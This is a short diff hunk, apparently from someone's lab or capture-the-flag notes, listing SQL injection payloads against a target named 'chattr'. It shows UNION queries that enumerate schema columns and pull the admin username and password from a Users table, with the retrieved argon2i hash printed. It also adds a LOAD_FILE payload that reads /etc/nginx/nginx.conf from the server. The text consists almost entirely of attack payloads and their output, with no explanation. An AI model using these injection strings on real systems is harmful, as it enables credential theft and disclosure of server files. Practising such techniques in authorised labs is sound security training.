@@ -13,3 +13,7 @@ cn') union select 1,2,column_name,table_name from information_schema.columns whe
 cn') union select 1,2,Username,Password from chattr.Users where Username='admin'-- -
 
 => $argon2i$v=19$m=2048,t=4,p=3$dk4wdDBraE0zZVllcEUudA$CdU8zKxmToQybvtHfs1d5nHzjxw9DhkdcVToq6HTgvU
+
+cn') union select 1,2,LOAD_FILE("/etc/nginx/nginx.conf"),4-- -
+
+<img width="1417" height="552" alt="image" src="https://github.com/user-attachments/assets/f6cb6c49-a7dc-4644-99c7-642dc60c409c" />
